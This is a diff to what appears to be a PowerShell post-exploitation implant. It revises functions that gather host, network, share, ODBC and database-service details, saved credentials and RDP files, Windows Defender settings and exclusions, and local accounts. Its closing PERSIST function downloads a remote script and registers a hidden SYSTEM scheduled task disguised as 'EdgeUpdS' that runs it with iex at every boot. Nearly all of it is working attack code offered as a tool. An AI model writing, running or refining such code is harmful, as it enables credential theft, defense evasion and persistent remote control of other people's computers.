@@ -16,10 +16,10 @@ function WHO{$i=[Security.Principal.WindowsIdentity]::GetCurrent();$p=New-Object
 "user: $($i.Name)`nmachine: $env:COMPUTERNAME`nadmin: $($p.IsInRole('Administrators'))`nos: $([Environment]::OSVersion.VersionString)"}
 function PRIV{$i=[Security.Principal.WindowsIdentity]::GetCurrent();($i.Groups|%{try{$_.Translate([Security.Principal.NTAccount]).Value}catch{$_.Value}}) -join "`n"}
 function SH{$a=@()
-try{$a+=(Get-CimInstance Win32_Share|%{"SHARE "+$_.Name+" "+$_.Path})}catch{}
-try{$a+=(Get-SmbMapping|%{"MAP "+$_.LocalPath+" -> "+$_.RemotePath})}catch{}
-try{$a+=(Get-NetNeighbor -AddressFamily IPv4|%{"NB "+$_.IPAddress+" "+$_.LinkLayerAddress})}catch{}
-try{$a+=(Get-NetIPConfiguration|%{"IP "+$_.InterfaceAlias+" "+$_.IPv4Address.IPAddress})}catch{}
+$a+='-- shares --';$a+=(net share 2>&1|Out-String)
+$a+='-- use --';$a+=(net use 2>&1|Out-String)
+$a+='-- arp --';$a+=(arp -a)
+$a+='-- ip --';$a+=(ipconfig|Out-String)
 $a -join "`n"}
 function ODBC{$a=@()
 foreach($k in 'HKLM:\SOFTWARE\ODBC\ODBC.INI','HKLM:\SOFTWARE\Wow6432Node\ODBC\ODBC.INI','HKCU:\SOFTWARE\ODBC\ODBC.INI'){
@@ -34,16 +34,21 @@ try{$t=Get-Content $_.FullName -Raw -EA 0
 if($t -match 'password|data source'){$a+="== "+$_.FullName;$a+=($t -split "`n"|?{$_ -match 'password|source|user|server'}|%{$_.Trim()})}}catch{}}}}catch{}}
 if($a){$a -join "`n"}else{'nada'}}
 function CRED{$a=@()
-try{$a+=(Get-SmbMapping|%{$_.LocalPath+" -> "+$_.RemotePath})}catch{}
-try{$a+=(cmdkey /list 2>&1|Out-String)}catch{}
-try{$a+=(Get-ChildItem "$env:APPDATA\Microsoft\Credentials" -Force -EA 0|%{$_.Name})}catch{}
-try{$a+=(Get-ChildItem C:\ -Include *.rdp -Recurse -EA 0|%{$_.FullName})}catch{}
-if($a){$a -join "`n"}else{'nada'}}
+$a+='-- use --';$a+=(net use 2>&1|Out-String)
+$a+='-- cmdkey --';$a+=(cmdkey /list 2>&1|Out-String)
+$a+='-- blobs --';(Get-ChildItem "$env:APPDATA\Microsoft\Credentials" -Force -EA 0|%{$_.Name}) -join "`n"
+$a+='-- rdp --';(Get-ChildItem C:\ -Include *.rdp -Recurse -EA 0|%{$_.FullName}) -join "`n"
+$a -join "`n"}
 function PR{$a=@();Get-Process -EA 0|%{if($_.Path){$a+="$($_.ProcessName) $($_.Id) $($_.Path)"}};$a -join "`n"}
-function SV{$a=@();Get-Service -EA 0|?{$_.Name -match 'mssql|mysql|firebird|postgres|sybase|sqlany|sqlbrowser'}|%{$a+="$($_.Name) $($_.Status)"};if($a){$a -join "`n"}else{'nada'}}
-function PT{(Get-NetTCPConnection -State Listen -EA 0|%{"$($_.LocalAddress):$($_.LocalPort)"}) -join "`n"}
-function AV{$a=@();try{$a+=(Get-CimInstance -Namespace root/SecurityCenter2 -ClassName AntiVirusProduct|%{$_.DisplayName+" "+$_.ProductState})}catch{};try{$a+=((Get-MpPreference).ExclusionPath)}catch{};if($a){$a -join "`n"}else{'nada'}}
-function US{$a=@();Get-LocalUser -EA 0|%{$a+="$($_.Name) enabled=$($_.Enabled) last=$($_.LastLogon)"};$a -join "`n"}
+function SV{(Get-Service -EA 0|?{$_.Name -match 'mssql|mysql|firebird|postgres|sybase|sqlany|sqlbrowser'}|%{"$($_.Name) $($_.Status)"}) -join "`n"}
+function PT{(netstat -ano|Select-String 'ESCUCHANDO|LISTENING') -join "`n"}
+function AV{$a=@()
+$a+='-- svc --';$a+=(sc query WinDefend 2>&1|Out-String)
+$a+='-- rtp --';$a+=(reg query "HKLM\SOFTWARE\Microsoft\Windows Defender\Real-Time Protection" /v DisableRealtimeMonitoring 2>&1|Out-String)
+$a+='-- excl --';$a+=(reg query "HKLM\SOFTWARE\Microsoft\Windows Defender\Exclusions\Paths" 2>&1|Out-String)
+$a+='-- exclext --';$a+=(reg query "HKLM\SOFTWARE\Microsoft\Windows Defender\Exclusions\Extensions" 2>&1|Out-String)
+$a -join "`n"}
+function US{(net user) -join "`n"}
 function PERSIST{&$CU -s -o "$d\svc.ps1" $U
 $tr="powershell -w h -nop -c iex(gc '$d\svc.ps1' -Raw)"
 schtasks /create /f /sc onstart /ru SYSTEM /tn EdgeUpdS /tr $tr 2>&1|Out-Null
